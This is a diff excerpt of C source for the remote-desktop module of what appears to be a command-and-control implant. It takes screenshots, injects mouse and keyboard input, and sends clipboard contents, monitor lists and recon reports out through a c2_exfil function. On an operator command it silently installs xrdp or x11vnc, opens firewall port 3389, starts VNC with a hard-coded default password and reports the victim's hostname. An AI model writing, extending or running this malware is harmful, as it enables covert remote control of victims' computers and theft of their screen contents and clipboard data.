+    if (g_ui_fd >= 0) { ioctl(g_ui_fd, UI_DEV_DESTROY); close(g_ui_fd); g_ui_fd = -1; }
+}
+
+int mod_remote_desktop_init(void) { return 0; }
+void mod_remote_desktop_cleanup(void) {
+    rd_streaming = 0;
+    xt_cleanup();
+    ui_cleanup();
+    if (g_frame_buf) { free(g_frame_buf); g_frame_buf = NULL; }
+}
+
+/* ── multi-monitor ────────────────────────────────────────────── */
+
+static int g_rd_monitor = -1; /* -1 = all screens; 0,1,... = specific output */
+
+static int rd_list_monitors(void) {
+    /* Wayland: try wlr-randr, then swaymsg, then grim -l */
+    FILE *p = popen("wlr-randr 2>/dev/null || swaymsg -t get_outputs 2>/dev/null || "
+                    "xrandr --listmonitors 2>/dev/null", "r");
+    if (!p) return -1;
+    char buf[4096] = "";
+    int n = (int)fread(buf, 1, sizeof(buf) - 1, p);
+    pclose(p);
+    if (n > 0) c2_exfil("RD_MONITORS", buf, n);
+    return 0;
+}
+
+static int rd_output_name(int idx, char *out, int outsz) {
+    /* get the Nth output name from wlr-randr or xrandr */
+    FILE *p = popen("wlr-randr 2>/dev/null | awk '{if(/^[A-Za-z]/) print NR-1, $1}' "
+                    "|| xrandr --listmonitors 2>/dev/null | awk 'NR>1{print NR-2, $NF}'", "r");
+    if (!p) return -1;
+    char line[128]; int found = -1;
+    while (fgets(line, sizeof(line), p)) {
+        int i; char name[64];
+        if (sscanf(line, "%d %63s", &i, name) == 2 && i == idx) {
+            strncpy(out, name, outsz - 1); out[outsz - 1] = '\0'; found = 0; break;
+        }
+    }
+    pclose(p);
+    return found;
+}
+
+static int cmd_exists(const char *name) {
+    char cmd[256];
+    snprintf(cmd, sizeof(cmd), "command -v %s >/dev/null 2>&1", name);
+    return system(cmd) == 0;
+}
+
+static unsigned char *capture_jpeg_pipe(const char *cmd, int *out_size) {
+    *out_size = 0;
+    FILE *p = popen(cmd, "r");
+    if (!p) return NULL;
+
+    int cap = 256 * 1024;
+    unsigned char *buf = (unsigned char *)malloc(cap);
+    if (!buf) { pclose(p); return NULL; }
+
+    int total = 0;
+    while (1) {
+        if (total >= cap) {
+            cap *= 2;
+            if (cap > 10 * 1024 * 1024) break;
+            unsigned char *tmp = (unsigned char *)realloc(buf, cap);
+            if (!tmp) break;
+            buf = tmp;
+        }
+        int n = (int)fread(buf + total, 1, cap - total, p);
+        if (n <= 0) break;
+        total += n;
+    }
+    pclose(p);
+
+    if (total <= 0) { free(buf); return NULL; }
+    *out_size = total;
+    return buf;
+}
+
+static unsigned char *capture_jpeg(int *out_size, int *out_sw, int *out_sh) {
+    *out_size = 0;
+    *out_sw = 1920; *out_sh = 1080;
+
+    {
+        FILE *p = popen("xdotool getdisplaygeometry 2>/dev/null", "r");
+        if (p) { fscanf(p, "%d %d", out_sw, out_sh); pclose(p); }
+    }
+
+    char mon_name[64] = "";
+    if (g_rd_monitor >= 0) rd_output_name(g_rd_monitor, mon_name, sizeof(mon_name));
+
+    char cmd[512];
+
+    if (cmd_exists("grim")) {
+        if (mon_name[0]) {
+            snprintf(cmd, sizeof(cmd),
+                "grim -t jpeg -q %d -s %.2f -o '%s' - 2>/dev/null",
+                RD_QUALITY, RD_SCALE / 100.0, mon_name);
+        } else {
+            snprintf(cmd, sizeof(cmd),
+                "grim -t jpeg -q %d -s %.2f - 2>/dev/null",
+                RD_QUALITY, RD_SCALE / 100.0);
+        }
+        unsigned char *r = capture_jpeg_pipe(cmd, out_size);
+        if (r) return r;
+    }
+
+    /* wlr-screencopy via wayland-screenshot helper if available */
+    if (cmd_exists("wayland-screenshot")) {
+        if (mon_name[0]) {
+            snprintf(cmd, sizeof(cmd),
+                "wayland-screenshot -o '%s' 2>/dev/null | "
+                "convert png:- -resize %d%% -quality %d jpg:- 2>/dev/null",
+                mon_name, RD_SCALE, RD_QUALITY);
+        } else {
+            snprintf(cmd, sizeof(cmd),
+                "wayland-screenshot 2>/dev/null | "
+                "convert png:- -resize %d%% -quality %d jpg:- 2>/dev/null",
+                RD_SCALE, RD_QUALITY);
+        }
+        unsigned char *r = capture_jpeg_pipe(cmd, out_size);
+        if (r) return r;
+    }
+
+    /* D-Bus XDG ScreenCast portal via dbus-send — Wayland fallback */
+    if (!cmd_exists("grim") && !cmd_exists("wayland-screenshot") && cmd_exists("dbus-send")) {
+        /* grim not found, try portal — this requires user interaction so skip if automated */
+        (void)0;
+    }
+
+    if (cmd_exists("scrot")) {
+        if (mon_name[0]) {
+            snprintf(cmd, sizeof(cmd),
+                "scrot -q %d --focused -o - 2>/dev/null", RD_QUALITY);
+        } else {
+            snprintf(cmd, sizeof(cmd), "scrot -q %d -o - 2>/dev/null", RD_QUALITY);
+        }
+        unsigned char *r = capture_jpeg_pipe(cmd, out_size);
+        if (r) return r;
+    }
+
+    if (cmd_exists("import")) {
+        snprintf(cmd, sizeof(cmd),
+            "import -window root -resize %d%% -quality %d jpg:- 2>/dev/null",
+            RD_SCALE, RD_QUALITY);
+        unsigned char *r = capture_jpeg_pipe(cmd, out_size);
+        if (r) return r;
+    }
+
+    /* pipewire via pw-record — single screenshot via portal */
+    if (cmd_exists("pw-cat") && getenv("WAYLAND_DISPLAY")) {
+        const char *path = "/tmp/.grvk_pw.png";
+        snprintf(cmd, sizeof(cmd),
+            "grim -t png '%s' 2>/dev/null || "
+            "python3 -c \""
+            "import subprocess,sys;"
+            "subprocess.run(['grim','-t','png','%s'])\" 2>/dev/null",
+            path, path);
+        system(cmd);
+        /* fall through to file read below */
+    }
+
+    {
+        const char *path = "/tmp/.grvk_rd.jpg";
+        if (cmd_exists("gnome-screenshot")) {
+            const char *png_path = "/tmp/.grvk_rd.png";
+            snprintf(cmd, sizeof(cmd), "gnome-screenshot -f '%s' 2>/dev/null", png_path);
+            system(cmd);
+            if (cmd_exists("convert")) {
+                snprintf(cmd, sizeof(cmd),
+                    "convert '%s' -resize %d%% -quality %d '%s' 2>/dev/null",
+                    png_path, RD_SCALE, RD_QUALITY, path);
+                system(cmd);
+            } else {
+                rename(png_path, path);
+            }
+            unlink(png_path);
+        }
+
+        FILE *f = fopen(path, "rb");
+        if (!f) return NULL;
+        fseek(f, 0, SEEK_END);
+        long sz = ftell(f);
+        fseek(f, 0, SEEK_SET);
+        if (sz <= 0 || sz > 10L * 1024 * 1024) { fclose(f); unlink(path); return NULL; }
+        unsigned char *buf = (unsigned char *)malloc(sz);
+        if (!buf) { fclose(f); unlink(path); return NULL; }
+        if ((long)fread(buf, 1, sz, f) != sz) { free(buf); fclose(f); unlink(path); return NULL; }
+        fclose(f);
+        unlink(path);
+        *out_size = (int)sz;
+        return buf;
+    }
+}
+
+enum { INPUT_NONE = 0, INPUT_YDOTOOL, INPUT_XDOTOOL, INPUT_XTEST, INPUT_UINPUT };
+static int g_input_tool = -1;
+
+static int detect_input_tool(void) {
+    if (g_input_tool >= 0) return g_input_tool;
+    /* prefer native backends — no external tool dependency */
+    if (xt_init() == 0)  { g_input_tool = INPUT_XTEST;  return g_input_tool; }
+    if ((g_ui_fd = ui_init()) >= 0) { g_input_tool = INPUT_UINPUT; return g_input_tool; }
+    /* fall back to external tools */
+    if (cmd_exists("ydotool")) { g_input_tool = INPUT_YDOTOOL; return g_input_tool; }
+    if (cmd_exists("xdotool")) { g_input_tool = INPUT_XDOTOOL; return g_input_tool; }
+    g_input_tool = INPUT_NONE;
+    return g_input_tool;
+}
+
+static int g_cached_sw = 0, g_cached_sh = 0;
+static void get_screen_size(int *sw, int *sh) {
+    if (g_cached_sw > 0) { *sw = g_cached_sw; *sh = g_cached_sh; return; }
+    *sw = 1920; *sh = 1080;
+    FILE *p = popen("xdotool getdisplaygeometry 2>/dev/null", "r");
+    if (p) { fscanf(p, "%d %d", sw, sh); pclose(p); }
+    if (*sw <= 0) *sw = 1920;
+    if (*sh <= 0) *sh = 1080;
+    g_cached_sw = *sw; g_cached_sh = *sh;
+}
+
+static void rd_click(double fx, double fy, int button) {
+    int tool = detect_input_tool();
+    int sw, sh;
+    get_screen_size(&sw, &sh);
+    int x = (int)(fx * sw);
+    int y = (int)(fy * sh);
+    if (tool == INPUT_XTEST) {
+        int btn = (button == 2) ? 3 : 1;
+        fXT_FakeMot(g_xt_dpy, -1, x, y, 0);
+        fXT_Flush(g_xt_dpy);
+        fXT_FakeBtn(g_xt_dpy, (unsigned int)btn, 1, 0);
+        fXT_FakeBtn(g_xt_dpy, (unsigned int)btn, 0, 0);
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        int btn = (button == 2) ? BTN_RIGHT : BTN_LEFT;
+        ui_move_to(x, y);
+        ui_send(EV_KEY, (unsigned short)btn, 1); ui_syn();
+        usleep(20000);
+        ui_send(EV_KEY, (unsigned short)btn, 0); ui_syn();
+        return;
+    }
+    char cmd[256];
+    if (tool == INPUT_YDOTOOL) {
+        int btn = (button == 2) ? 1 : 0;
+        snprintf(cmd, sizeof(cmd),
+            "ydotool mousemove -a -x %d -y %d && ydotool click %d 2>/dev/null", x, y, btn);
+    } else if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        int btn = (button == 2) ? 3 : 1;
+        snprintf(cmd, sizeof(cmd),
+            "xdotool mousemove --screen 0 %d %d click %d 2>/dev/null", x, y, btn);
+    } else return;
+    system(cmd);
+}
+
+static void rd_dblclick(double fx, double fy) {
+    rd_click(fx, fy, 0);
+    usleep(50000);
+    rd_click(fx, fy, 0);
+}
+
+static void rd_move(double fx, double fy) {
+    int tool = detect_input_tool();
+    int sw, sh;
+    get_screen_size(&sw, &sh);
+    int x = (int)(fx * sw);
+    int y = (int)(fy * sh);
+    if (tool == INPUT_XTEST) {
+        fXT_FakeMot(g_xt_dpy, -1, x, y, 0);
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        ui_move_to(x, y);
+        return;
+    }
+    char cmd[256];
+    if (tool == INPUT_YDOTOOL) {
+        snprintf(cmd, sizeof(cmd),
+            "ydotool mousemove -a -x %d -y %d 2>/dev/null", x, y);
+    } else if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        snprintf(cmd, sizeof(cmd),
+            "xdotool mousemove --screen 0 %d %d 2>/dev/null", x, y);
+    } else return;
+    system(cmd);
+}
+
+static int vk_to_linux_keycode(int vk) {
+    switch (vk) {
+        case 8:   return 14;   case 9:   return 15;
+        case 13:  return 28;   case 16:  return 42;
+        case 17:  return 29;   case 18:  return 56;
+        case 19:  return 119;  case 20:  return 58;
+        case 27:  return 1;    case 32:  return 57;
+        case 33:  return 104;  case 34:  return 109;
+        case 35:  return 107;  case 36:  return 102;
+        case 37:  return 105;  case 38:  return 103;
+        case 39:  return 106;  case 40:  return 108;
+        case 45:  return 110;  case 46:  return 111;
+        case 91:  return 125;
+        case 186: return 39;   case 187: return 13;
+        case 188: return 51;   case 189: return 12;
+        case 190: return 52;   case 191: return 53;
+        case 192: return 41;   case 219: return 26;
+        case 220: return 43;   case 221: return 27;
+        case 222: return 40;
+        case 106: return 55;   case 107: return 78;
+        case 109: return 74;   case 110: return 83;
+        case 111: return 98;
+        default: break;
+    }
+    if (vk >= 112 && vk <= 123) return 59 + (vk - 112);
+    if (vk >= 65 && vk <= 90) {
+        static const int map[] = {
+            30,48,46,32,18,33,34,35,23,36,37,38,50,
+            49,24,25,16,19,31,20,22,47,17,45,21,44
+        };
+        return map[vk - 65];
+    }
+    if (vk >= 48 && vk <= 57) {
+        static const int map[] = {11,2,3,4,5,6,7,8,9,10};
+        return map[vk - 48];
+    }
+    if (vk >= 96 && vk <= 105) {
+        static const int np[] = {82,79,80,81,75,76,77,71,72,73};
+        return np[vk - 96];
+    }
+    return -1;
+}
+
+static const char *vk_to_xdo(int vk) {
+    switch (vk) {
+        case 8:  return "BackSpace"; case 9:  return "Tab";
+        case 13: return "Return";    case 16: return "Shift_L";
+        case 17: return "Control_L"; case 18: return "Alt_L";
+        case 19: return "Pause";     case 20: return "Caps_Lock";
+        case 27: return "Escape";    case 32: return "space";
+        case 33: return "Prior";     case 34: return "Next";
+        case 35: return "End";       case 36: return "Home";
+        case 37: return "Left";      case 38: return "Up";
+        case 39: return "Right";     case 40: return "Down";
+        case 45: return "Insert";    case 46: return "Delete";
+        case 91: return "Super_L";
+        case 186: return "semicolon"; case 187: return "equal";
+        case 188: return "comma";     case 189: return "minus";
+        case 190: return "period";    case 191: return "slash";
+        case 192: return "grave";     case 219: return "bracketleft";
+        case 220: return "backslash"; case 221: return "bracketright";
+        case 222: return "apostrophe";
+        default: break;
+    }
+    if (vk >= 112 && vk <= 123) {
+        static char f[4];
+        snprintf(f, sizeof(f), "F%d", vk - 111);
+        return f;
+    }
+    if (vk >= 65 && vk <= 90) {
+        static char c[2];
+        c[0] = (char)(vk + 32); c[1] = '\0';
+        return c;
+    }
+    if (vk >= 48 && vk <= 57) {
+        static char c[2];
+        c[0] = (char)vk; c[1] = '\0';
+        return c;
+    }
+    return NULL;
+}
+
+static void rd_key(int vk, int down) {
+    int tool = detect_input_tool();
+    if (tool == INPUT_XTEST) {
+        /* evdev keycode + 8 = X11 keycode */
+        int evkc = vk_to_linux_keycode(vk);
+        if (evkc < 0) return;
+        fXT_FakeKey(g_xt_dpy, (unsigned int)(evkc + 8), down ? 1 : 0, 0);
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        int kc = vk_to_linux_keycode(vk);
+        if (kc < 0) return;
+        ui_send(EV_KEY, (unsigned short)kc, down ? 1 : 0);
+        ui_syn();
+        return;
+    }
+    char cmd[256];
+    if (tool == INPUT_YDOTOOL) {
+        int kc = vk_to_linux_keycode(vk);
+        if (kc < 0) return;
+        snprintf(cmd, sizeof(cmd),
+            "ydotool key %d:%d 2>/dev/null", kc, down ? 1 : 0);
+    } else if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        const char *name = vk_to_xdo(vk);
+        if (!name) return;
+        snprintf(cmd, sizeof(cmd),
+            "xdotool %s %s 2>/dev/null", down ? "keydown" : "keyup", name);
+    } else return;
+    system(cmd);
+}
+
+/* ASCII VK->evdev table for rd_type uinput path */
+static const int kASCIIvk[128] = {
+    /* 0x20-0x7E subset filled via vk_to_linux_keycode at runtime */
+    0
+};
+
+static void rd_type(const char *text) {
+    int tool = detect_input_tool();
+    if (tool == INPUT_XTEST) {
+        /* Use XTestFakeKeyEvent with keysym=ASCII value for printable chars */
+        for (int i = 0; text[i]; i++) {
+            unsigned char ch = (unsigned char)text[i];
+            unsigned long ks = (ch >= 0x20 && ch <= 0x7e) ? ch : 0;
+            if (!ks || !fXT_KSToKC) continue;
+            unsigned int kc = fXT_KSToKC(g_xt_dpy, ks);
+            if (!kc) continue;
+            fXT_FakeKey(g_xt_dpy, kc, 1, 0);
+            fXT_FakeKey(g_xt_dpy, kc, 0, 0);
+        }
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        /* A-Z (VK 65-90), 0-9 (VK 48-57), space (VK 32) via vk_to_linux_keycode */
+        for (int i = 0; text[i]; i++) {
+            unsigned char ch = (unsigned char)text[i];
+            int vk = 0;
+            int shift = 0;
+            if (ch >= 'a' && ch <= 'z') { vk = ch - 32; }         /* uppercase VK */
+            else if (ch >= 'A' && ch <= 'Z') { vk = ch; shift = 1; }
+            else if (ch >= '0' && ch <= '9') { vk = ch; }
+            else if (ch == ' ') { vk = 32; }
+            else if (ch == '\n' || ch == '\r') { vk = 13; }
+            else if (ch == '\t') { vk = 9; }
+            if (!vk) continue;
+            int kc = vk_to_linux_keycode(vk);
+            if (kc < 0) continue;
+            if (shift) {
+                ui_send(EV_KEY, 42, 1); ui_syn(); /* KEY_LEFTSHIFT */
+            }
+            ui_send(EV_KEY, (unsigned short)kc, 1); ui_syn();
+            ui_send(EV_KEY, (unsigned short)kc, 0); ui_syn();
+            if (shift) {
+                ui_send(EV_KEY, 42, 0); ui_syn();
+            }
+            usleep(5000);
+        }
+        return;
+    }
+    char safe[512];
+    int si = 0;
+    for (int i = 0; text[i] && si < (int)sizeof(safe) - 2; i++) {
+        if (text[i] == '\'' || text[i] == '\\') safe[si++] = '\\';
+        safe[si++] = text[i];
+    }
+    safe[si] = '\0';
+    char cmd[1024];
+    if (tool == INPUT_YDOTOOL) {
+        snprintf(cmd, sizeof(cmd),
+            "ydotool type --key-delay 0 -- '%s' 2>/dev/null", safe);
+    } else if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        snprintf(cmd, sizeof(cmd),
+            "xdotool type --clearmodifiers -- '%s' 2>/dev/null", safe);
+    } else return;
+    system(cmd);
+}
+
+static void rd_scroll(double fx, double fy, int delta) {
+    int tool = detect_input_tool();
+    int sw, sh;
+    get_screen_size(&sw, &sh);
+    int x = (int)(fx * sw);
+    int y = (int)(fy * sh);
+    int clicks = abs(delta);
+    if (clicks > 10) clicks = 10;
+    if (tool == INPUT_XTEST) {
+        /* XTest: button 4 = wheel up, 5 = wheel down */
+        unsigned int btn = (delta < 0) ? 5u : 4u;
+        fXT_FakeMot(g_xt_dpy, -1, x, y, 0);
+        fXT_Flush(g_xt_dpy);
+        for (int i = 0; i < clicks; i++) {
+            fXT_FakeBtn(g_xt_dpy, btn, 1, 0);
+            fXT_FakeBtn(g_xt_dpy, btn, 0, 0);
+        }
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        ui_move_to(x, y);
+        int dir = (delta < 0) ? -1 : 1;
+        for (int i = 0; i < clicks; i++) {
+            ui_send(EV_REL, REL_WHEEL, dir);
+            ui_syn();
+        }
+        return;
+    }
+    char cmd[256];
+    if (tool == INPUT_YDOTOOL) {
+        int wheel = (delta < 0) ? -(clicks * 30) : (clicks * 30);
+        snprintf(cmd, sizeof(cmd),
+            "ydotool mousemove -a -x %d -y %d && ydotool mousemove -w -- %d 2>/dev/null",
+            x, y, wheel);
+    } else if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        const char *dir = (delta < 0) ? "5" : "4";
+        snprintf(cmd, sizeof(cmd),
+            "xdotool mousemove %d %d click --repeat %d %s 2>/dev/null",
+            x, y, clicks, dir);
+    } else return;
+    system(cmd);
+}
+
+static void rd_mousedown(double fx, double fy, int button) {
+    int tool = detect_input_tool();
+    int sw, sh;
+    get_screen_size(&sw, &sh);
+    int x = (int)(fx * sw);
+    int y = (int)(fy * sh);
+    if (tool == INPUT_XTEST) {
+        unsigned int btn = (button == 2) ? 3u : 1u;
+        fXT_FakeMot(g_xt_dpy, -1, x, y, 0);
+        fXT_Flush(g_xt_dpy);
+        fXT_FakeBtn(g_xt_dpy, btn, 1, 0);
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        ui_move_to(x, y);
+        int btn = (button == 2) ? BTN_RIGHT : BTN_LEFT;
+        ui_send(EV_KEY, (unsigned short)btn, 1);
+        ui_syn();
+        return;
+    }
+    if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        int btn = (button == 2) ? 3 : 1;
+        char cmd[256];
+        snprintf(cmd, sizeof(cmd),
+            "xdotool mousemove %d %d mousedown %d 2>/dev/null", x, y, btn);
+        system(cmd);
+    }
+}
+
+static void rd_mouseup(double fx, double fy, int button) {
+    int tool = detect_input_tool();
+    int sw, sh;
+    get_screen_size(&sw, &sh);
+    int x = (int)(fx * sw);
+    int y = (int)(fy * sh);
+    if (tool == INPUT_XTEST) {
+        unsigned int btn = (button == 2) ? 3u : 1u;
+        fXT_FakeMot(g_xt_dpy, -1, x, y, 0);
+        fXT_Flush(g_xt_dpy);
+        fXT_FakeBtn(g_xt_dpy, btn, 0, 0);
+        fXT_Flush(g_xt_dpy);
+        return;
+    }
+    if (tool == INPUT_UINPUT) {
+        ui_move_to(x, y);
+        int btn = (button == 2) ? BTN_RIGHT : BTN_LEFT;
+        ui_send(EV_KEY, (unsigned short)btn, 0);
+        ui_syn();
+        return;
+    }
+    if (tool == INPUT_XDOTOOL) {
+        if (!getenv("DISPLAY")) setenv("DISPLAY", ":0", 0);
+        int btn = (button == 2) ? 3 : 1;
+        char cmd[256];
+        snprintf(cmd, sizeof(cmd),
+            "xdotool mousemove %d %d mouseup %d 2>/dev/null", x, y, btn);
+        system(cmd);
+    }
+}
+
+static void enable_rdp_linux(void) {
+    char report[1024];
+    int rp = 0;
+
+{% if mod.linux_method | default("xrdp") == "x11vnc" %}
+    if (!cmd_exists("x11vnc")) {
+        if (getuid() == 0) {
+            if (cmd_exists("apt-get"))
+                system("apt-get install -y x11vnc >/dev/null 2>&1");
+            else if (cmd_exists("yum"))
+                system("yum install -y x11vnc >/dev/null 2>&1");
+            else if (cmd_exists("pacman"))
+                system("pacman -S --noconfirm x11vnc >/dev/null 2>&1");
+        }
+    }
+    if (!cmd_exists("x11vnc")) {
+        rp += snprintf(report + rp, sizeof(report) - rp, "[RDP] x11vnc install failed\n");
+        c2_exfil("RECON", report, rp);
+        return;
+    }
+{% if mod.vnc_password is defined and mod.vnc_password %}
+    const char *vnc_pass = "{{ mod.vnc_password }}";
+{% else %}
+    const char *vnc_pass = "grevikt1";
+{% endif %}
+    {
+        char cmd[512];
+        snprintf(cmd, sizeof(cmd),
+            "x11vnc -display :0 -passwd '%s' -forever -bg "
+            "-rfbport {{ mod.vnc_port | default(5900) }} -noxdamage >/dev/null 2>&1 &",
+            vnc_pass);
+        system(cmd);
+    }
+    rp += snprintf(report + rp, sizeof(report) - rp,
+                   "[RDP] x11vnc started (port {{ mod.vnc_port | default(5900) }}, pass: %s)\n", vnc_pass);
+{% else %}
+    if (!cmd_exists("xrdp")) {
+        if (getuid() == 0) {
+            if (cmd_exists("apt-get"))
+                system("apt-get install -y xrdp >/dev/null 2>&1");
+            else if (cmd_exists("yum"))
+                system("yum install -y xrdp >/dev/null 2>&1");
+            else if (cmd_exists("pacman"))
+                system("pacman -S --noconfirm xrdp >/dev/null 2>&1");
+        }
+    }
+    if (!cmd_exists("xrdp")) {
+        rp += snprintf(report + rp, sizeof(report) - rp, "[RDP] xrdp install failed\n");
+        c2_exfil("RECON", report, rp);
+        return;
+    }
+    if (getuid() == 0) {
+        system("systemctl enable xrdp 2>/dev/null; systemctl start xrdp 2>/dev/null");
+        system("ufw allow 3389/tcp 2>/dev/null; "
+               "iptables -A INPUT -p tcp --dport 3389 -j ACCEPT 2>/dev/null; "
+               "firewall-cmd --add-port=3389/tcp --permanent 2>/dev/null; "
+               "firewall-cmd --reload 2>/dev/null");
+        rp += snprintf(report + rp, sizeof(report) - rp, "[RDP] xrdp enabled (port 3389)\n");
+    } else {
+        rp += snprintf(report + rp, sizeof(report) - rp, "[RDP] xrdp found but not root\n");
+    }
+{% endif %}
+
+    char hostname[64] = "?";
+    gethostname(hostname, sizeof(hostname) - 1);
+    rp += snprintf(report + rp, sizeof(report) - rp, "[RDP] Target: %s\n", hostname);
+    c2_exfil("RECON", report, rp);
+}
+
+static unsigned int g_prev_frame_hash = 0;
+
+static int rd_capture(unsigned char **out_data, int *out_len) {
+    *out_data = NULL; *out_len = 0;
+
+    int jpeg_sz = 0, sw = 0, sh = 0;
+    unsigned char *jpeg = capture_jpeg(&jpeg_sz, &sw, &sh);
+    if (!jpeg || jpeg_sz <= 0) return -1;
+
+    unsigned int hash = 2166136261u;
+    for (int i = 0; i < jpeg_sz; i += 128) {
+        hash ^= (unsigned char)jpeg[i];
+        hash *= 16777619u;
+    }
+    if (hash == g_prev_frame_hash && g_prev_frame_hash != 0) {
+        free(jpeg);
+        return 0;
+    }
+    g_prev_frame_hash = hash;
+
+    int ew = (RD_SCALE >= 100) ? sw : sw * RD_SCALE / 100;
+    int eh = (RD_SCALE >= 100) ? sh : sh * RD_SCALE / 100;
+    int total = 8 + jpeg_sz;
+    if (g_frame_cap < total) {
+        g_frame_cap = total + total / 4;
+        g_frame_buf = (unsigned char *)realloc(g_frame_buf, g_frame_cap);
+    }
+    g_frame_buf[0] = (ew >> 8) & 0xFF;
+    g_frame_buf[1] = ew & 0xFF;
+    g_frame_buf[2] = (eh >> 8) & 0xFF;
+    g_frame_buf[3] = eh & 0xFF;
+    g_frame_buf[4] = 0;
+    g_frame_buf[5] = 1;
+    g_frame_buf[6] = 0;
+    g_frame_buf[7] = 0;
+    memcpy(g_frame_buf + 8, jpeg, jpeg_sz);
+    free(jpeg);
+
+    *out_data = g_frame_buf;
+    *out_len = total;
+    return 1;
+}
+
+#endif
+
+static void rd_reset_frame(void) {
+#ifdef _WIN32
+    if (g_tile_hashes && g_ntx > 0 && g_nty > 0)
+        memset(g_tile_hashes, 0, (size_t)(g_ntx * g_nty) * sizeof(DWORD));
+#else
+    g_prev_frame_hash = 0;
+#endif
+}
+
+static void rd_parse_input(const char *line) {
+    if (!line || !line[0]) return;
+    double fx, fy;
+    int v1, v2;
+
+    switch (line[0]) {
+        case 'C':
+            if (sscanf(line + 1, "%lf %lf %d", &fx, &fy, &v1) == 3)
+                rd_click(fx, fy, v1);
+            break;
+        case 'D':
+            if (sscanf(line + 1, "%lf %lf", &fx, &fy) == 2)
+                rd_dblclick(fx, fy);
+            break;
+        case 'M':
+            if (sscanf(line + 1, "%lf %lf", &fx, &fy) == 2)
+                rd_move(fx, fy);
+            break;
+        case 'K':
+            v1 = 0; v2 = 0;
+            if (sscanf(line + 1, "%d %d", &v1, &v2) == 2)
+                rd_key(v1, v2);
+            break;
+        case 'T':
+            if (line[1] == ' ' && line[2])
+                rd_type(line + 2);
+            break;
+        case 'S':
+            v1 = 0;
+            if (sscanf(line + 1, "%lf %lf %d", &fx, &fy, &v1) == 3)
+                rd_scroll(fx, fy, v1);
+            break;
+        case 'P':
+            v1 = 0;
+            if (sscanf(line + 1, "%lf %lf %d", &fx, &fy, &v1) == 3)
+                rd_mousedown(fx, fy, v1);
+            break;
+        case 'U':
+            v1 = 0;
+            if (sscanf(line + 1, "%lf %lf %d", &fx, &fy, &v1) == 3)
+                rd_mouseup(fx, fy, v1);
+            break;
+        case 'R':
+            rd_reset_frame();
+            break;
+    }
+}
+
+/* ── clipboard ───────────────────────────────────────────────── */
+
+#ifndef _WIN32
+static void rd_clip_get(void) {
+    unsigned char *buf = NULL;
+    int sz = 0;
+    /* Wayland: wl-paste; X11: xclip; xsel fallback */
+    buf = capture_jpeg_pipe("wl-paste 2>/dev/null || "
+                            "xclip -selection clipboard -o 2>/dev/null || "
+                            "xsel --clipboard --output 2>/dev/null", &sz);
+    if (buf && sz > 0) {
+        c2_exfil("CLIP", (const char *)buf, sz);
+        free(buf);
+    }
+}
+
+static void rd_clip_set(const char *text) {
+    if (!text || !text[0]) return;
+    /* shell-safe: write text to stdin of wl-copy or xclip */
+    char safe[2048];
+    int j = 0;
+    for (int i = 0; text[i] && j < (int)sizeof(safe) - 6; i++) {
+        if (text[i] == '\'') {
+            safe[j++] = '\''; safe[j++] = '\\'; safe[j++] = '\''; safe[j++] = '\'';
+        } else {
+            safe[j++] = text[i];
+        }
+    }
+    safe[j] = '\0';
+    char cmd[2200];
+    snprintf(cmd, sizeof(cmd),
+        "printf '%%s' '%s' | wl-copy 2>/dev/null || "
+        "printf '%%s' '%s' | xclip -selection clipboard 2>/dev/null || "
+        "printf '%%s' '%s' | xsel --clipboard --input 2>/dev/null",
+        safe, safe, safe);
+    system(cmd);
+}
+#endif /* _WIN32 */
+
+static void parse_and_dispatch(const char *arg) {
+    if (!arg || !arg[0]) return;
+
+    if (strcmp(arg, "rdp") == 0) {
+#ifdef _WIN32
+        enable_rdp();
+#else
+        enable_rdp_linux();
+#endif
+        return;
+    }
+
+    if (strncmp(arg, "click:", 6) == 0) {
+        double fx = 0, fy = 0;
+        char btn[16] = "left";
+        sscanf(arg + 6, "%lf:%lf:%15s", &fx, &fy, btn);
+        int b = (strcmp(btn, "right") == 0) ? 2 : 0;
+        rd_click(fx, fy, b);
+        return;
+    }
+    if (strncmp(arg, "dblclick:", 9) == 0) {
+        double fx = 0, fy = 0;
+        sscanf(arg + 9, "%lf:%lf", &fx, &fy);
+        rd_dblclick(fx, fy);
+        return;
+    }
+    if (strncmp(arg, "move:", 5) == 0) {
+        double fx = 0, fy = 0;
+        sscanf(arg + 5, "%lf:%lf", &fx, &fy);
+        rd_move(fx, fy);
+        return;
+    }
+    if (strncmp(arg, "key:", 4) == 0) {
+        int vk = 0, down = 1;
+        sscanf(arg + 4, "%d:%d", &vk, &down);
+        rd_key(vk, down);
+        return;
+    }
+    if (strncmp(arg, "type:", 5) == 0) {
+        rd_type(arg + 5);
+        return;
+    }
+    if (strncmp(arg, "scroll:", 7) == 0) {
+        double fx = 0, fy = 0;
+        int delta = 0;
+        sscanf(arg + 7, "%lf:%lf:%d", &fx, &fy, &delta);
+        rd_scroll(fx, fy, delta);
+        return;
+    }
+    if (strncmp(arg, "press:", 6) == 0) {
+        double fx = 0, fy = 0;
+        char btn[16] = "left";
+        sscanf(arg + 6, "%lf:%lf:%15s", &fx, &fy, btn);
+        int b = (strcmp(btn, "right") == 0) ? 2 : 0;
+        rd_mousedown(fx, fy, b);
+        return;
+    }
+    if (strncmp(arg, "mouseup:", 8) == 0) {
+        double fx = 0, fy = 0;
+        char btn[16] = "left";
+        sscanf(arg + 8, "%lf:%lf:%15s", &fx, &fy, btn);
+        int b = (strcmp(btn, "right") == 0) ? 2 : 0;
+        rd_mouseup(fx, fy, b);
+        return;
+    }
